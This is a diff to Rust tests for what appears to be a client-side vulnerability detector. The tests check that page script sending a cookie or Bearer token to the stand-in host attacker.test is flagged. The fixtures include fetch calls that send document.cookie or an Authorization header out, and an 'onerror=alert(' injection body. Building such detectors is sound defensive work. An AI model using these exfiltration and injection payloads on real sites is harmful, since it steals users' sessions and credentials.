@@ -11,7 +11,7 @@ use renderer_html::Parser;
 use renderer_js::interpret::Rest as Script;
 use renderer_js::store::Store;
 use renderer_page::{Answer, Pages, Rest, Visit};
-use renderer_solver::{Came, Explorer, Finding, Flags, Key, Sink, Step, Waits};
+use renderer_solver::{Attacked, Came, Explorer, Finding, Flags, Key, Sink, Step, Waits};
 
 const VISIT: &[(&str, &str)] = &[
     ("location.hash", "#a"),
@@ -915,16 +915,19 @@ fn a_reply_of_the_attackers_server_runs() {
     ] {
         let visit = [VISIT, &[("location.href", "https://a.test/p")]].concat();
         let explorer = solved(&store, script, &visit);
-        let found: Vec<_> = explorer.findings.iter().collect();
-        let [asks, runs] = &found[..] else {
-            panic!("{script}: {found:?} {:?}", explorer.unsought());
+        let [runs] = &explorer.findings[..] else {
+            panic!(
+                "{script}: {:?} {:?}",
+                explorer.findings,
+                explorer.unsought()
+            );
         };
-        let sent = asks.request.as_ref().expect("the page asks");
-        let sent = (&*sent.method, &*sent.address);
-        assert_eq!(
-            (asks.sink, sent),
-            (Sink::Request, ("GET", "https://attacker.test/"))
-        );
+        // That the page asks there is no finding.
+        let mut asks = explorer.attacked.iter();
+        let is_it = |of: &Attacked| {
+            (&*of.sent.method, &*of.sent.address) == ("GET", "https://attacker.test/")
+        };
+        assert!(asks.any(is_it), "{:?}", explorer.attacked);
         assert_eq!((runs.sink, &runs.request), (Sink::InnerHtml, &None));
         let [
             Step::Serve {
@@ -940,6 +943,34 @@ fn a_reply_of_the_attackers_server_runs() {
         assert_eq!(address, "https://attacker.test/");
         assert!(body.contains("onerror=alert("), "{body}");
         assert_eq!(name.as_deref(), Some("https://attacker.test/"));
+    }
+}
+
+/// A request to the attacker's server is a finding by itself where it brings them what the page alone has, and only there.
+#[test]
+fn a_request_that_brings_a_token_is_a_finding() {
+    let store = renderer_page::asked_store();
+    for (options, is_one) in [
+        ("{ headers: { Authorization: 'Bearer t1' } }", true),
+        ("{ method: 'POST', body: document.cookie }", true),
+        ("{ headers: { 'X-Client': 'web' } }", false),
+    ] {
+        let markup = format!("<!doctype html><body><script>fetch(name, {options})</script>");
+        let visit = [VISIT, &[("location.href", "https://a.test/p")]].concat();
+        let visit = Visit {
+            cookies: &["a=1"],
+            ..Visit::of(&visit)
+        };
+        let mut explorer = Explorer::new(&store, &markup, &visit);
+        for _ in 0..100 {
+            explorer.turn(1000);
+            for ask in explorer.asks() {
+                explorer.came(ask.number, Came::Unsent);
+            }
+        }
+        let sinks: Vec<Sink> = explorer.findings.iter().map(|of| of.sink).collect();
+        let expected = if is_one { &[Sink::Request][..] } else { &[] };
+        assert_eq!(sinks, expected, "{options}");
     }
 }
 
